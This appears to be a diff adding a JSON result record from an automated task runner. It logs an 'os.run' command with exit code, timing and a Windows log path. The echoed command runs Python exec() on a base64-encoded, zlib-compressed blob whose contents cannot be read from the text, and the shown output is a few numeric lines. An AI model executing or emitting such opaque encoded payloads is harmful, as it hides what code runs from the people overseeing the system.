@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-ig-df4-small-001",
+  "replyTo": "task-20261129-ig-df4-small-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:23:25.158535+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9kcFOhDAQhu88BZdNwS3QEnSRTU8aDxq9aLwYs+lCC3UXWjusik9vu2T15hz+Tr/+03SmqjfajiEctsbqWgBgDYFh6KrKbtVwgOReNIpnaoCRt5b3m2tZ3Ozh4f7u2aa9KVCgIe35zrksRH9lj3xotvora2SRQc/3e4TFl4Jxo3fsyR5EHFj9CewlorQkS1qu8DEpVnmMZ1aUlzMryerEypzMjFJ6Eb8GipFAahtOBE80VEPoL62C0IXHhrvWPOVDK6I8nk98dCyaaDKROMvyNWcTWXrvWbfeMr7sfm2S/dNRBosmfTMtWqjfgr85pvYwRC9Iyt6IFmGUTF4+nAhrtfUbAKc0Pfe5Qti4RboRC6i8jR790mlttWErQqpFU114xVDzvTiihKJFtE045rGzv8+VOcLyFdedqE/DPr3PWDWMEXpEWLmPTg0fu7QVI6hvEck4Xqslo8EP7DyYHQ==')).decode())\nS 0 6353\nS 1 6917\nS 2 7449\nS 3 7523\nS 4 7971\nS 5 7048\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-105325.log",
+    "duration_ms": 4048,
+    "success": true
+  }
+}
